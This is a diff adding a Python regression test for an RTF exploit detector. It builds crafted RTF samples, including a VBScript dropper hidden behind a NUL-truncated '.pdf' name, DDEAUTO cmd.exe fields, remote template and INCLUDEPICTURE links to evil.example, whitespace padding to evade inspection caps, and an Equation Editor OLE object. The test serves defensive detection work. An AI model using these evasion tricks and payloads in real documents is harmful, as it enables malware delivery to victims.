@@ -351,3 +351,66 @@ def test_rtf_benign_real_world_patterns_zero_fp():
         assert not f.fonttbl_overflow
         assert not f.trailing_payload
         assert not f.inspect_truncated
+
+
+def test_rtf_review_r1_nul_truncation_ignorable_groups_and_overflow_guards():
+    """Goldfish review r1 regressions: NUL-byte truncation, {\\*\\...} in snippets, tail/fldinst caps."""
+    # Major 1a: NUL-padded OLE1 class_name ("Package\x00x" and "OLE2Link\x00x") must truncate at first NUL
+    vbs = b'CreateObject("WScript.Shell").Run "calc"'
+    # Major 1b: temp_path "dropper.vbs\x00.pdf" must resolve to .vbs, not .pdf
+    pkg_native = _build_ole10_package(
+        b"Invoice.pdf",
+        b"C:\\a\\Invoice.pdf",
+        b"C:\\Temp\\dropper.vbs\x00.pdf",
+        vbs,
+    )
+    ole1_nul_pkg = _ole1_embedded(b"Package\x00x", pkg_native)
+    rtf_pkg = b"{\\rtf1\\object{\\*\\objdata " + ole1_nul_pkg.hex().encode("ascii") + b"}}"
+    extracted = list(iter_rtf_objects(rtf_pkg))
+    assert len(extracted) == 1
+    assert extracted[0][0].endswith(".vbs")
+    assert extracted[0][1] == vbs
+
+    ole1_nul_link = _ole1_linked(b"OLE2Link\x00junk", b"https://evil.example/a.hta")
+    rtf_link = b"{\\rtf1\\object{\\*\\objdata " + ole1_nul_link.hex().encode("ascii") + b"}}"
+    f_link = inspect_rtf_exploits(rtf_link)
+    assert f_link.dangerous_ole_class is True
+    assert f_link.linked_external is True
+
+    # Major 2a: Tail \bin999999999 overflow must NOT silently suppress trailing payload -> inspect_truncated
+    rtf_tail_ov = b"{\\rtf1\\ansi hi}\\bin999999999 " + b"{extra_group_payload_123456}" * 12
+    assert inspect_rtf_exploits(rtf_tail_ov).inspect_truncated is True
+
+    # Major 2b: \fldinst >1024 B padding before DDEAUTO/INCLUDEPICTURE -> inspect_truncated
+    rtf_fld_pad1 = b"{\\rtf1{\\field{\\*\\fldinst " + (b" " * 1100) + b"DDEAUTO cmd.exe}}}"
+    rtf_fld_pad2 = (
+        b"{\\rtf1{\\field{\\*\\fldinst INCLUDEPICTURE "
+        + (b" " * 1100)
+        + b'"https://evil.example/x.png"}}}'
+    )
+    assert inspect_rtf_exploits(rtf_fld_pad1).inspect_truncated is True
+    assert inspect_rtf_exploits(rtf_fld_pad2).inspect_truncated is True
+    # Benign long HYPERLINK (>1024 B) must NOT false-positive as inspect_truncated or external_field
+    rtf_long_hl = (
+        b'{\\rtf1{\\field{\\*\\fldinst HYPERLINK "https://example.org/'
+        + (b"a" * 1100)
+        + b'"}}}'
+    )
+    f_hl = inspect_rtf_exploits(rtf_long_hl)
+    assert f_hl.external_field is False
+    assert f_hl.inspect_truncated is False
+
+    # Major 3: {\*\...} ignorable groups inside \fldinst and \template must be skipped cleanly
+    rtf_ign_dde = b"{\\rtf1{\\field{\\*\\fldinst {\\*\\a x}DDEAUTO c:\\\\windows\\\\system32\\\\cmd.exe}}}"
+    rtf_ign_inc = b'{\\rtf1{\\field{\\*\\fldinst {\\*\\a x}INCLUDEPICTURE "https://evil.example/x.png"}}}'
+    rtf_ign_tpl = b"{\\rtf1{\\*\\template ht{\\*\\a x}tps://evil.example/a.dotm}}"
+    assert inspect_rtf_exploits(rtf_ign_dde).external_field is True
+    assert inspect_rtf_exploits(rtf_ign_inc).external_field is True
+    assert inspect_rtf_exploits(rtf_ign_tpl).remote_template is True
+
+    # Nit 2: negative numparam directly before '{' without whitespace (\objdata-1{\*\x}...)
+    ole_payload = b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1" + b"\x00" * 64
+    ole1_eq = _ole1_embedded(b"Equation.3", ole_payload).hex().encode("ascii")
+    rtf_neg = b"{\\rtf1\\object{\\*\\objdata-1{\\*\\junk 1234}" + ole1_eq + b"}}"
+    assert len(list(iter_rtf_objects(rtf_neg))) == 1
+    assert inspect_rtf_exploits(rtf_neg).equation_editor is True
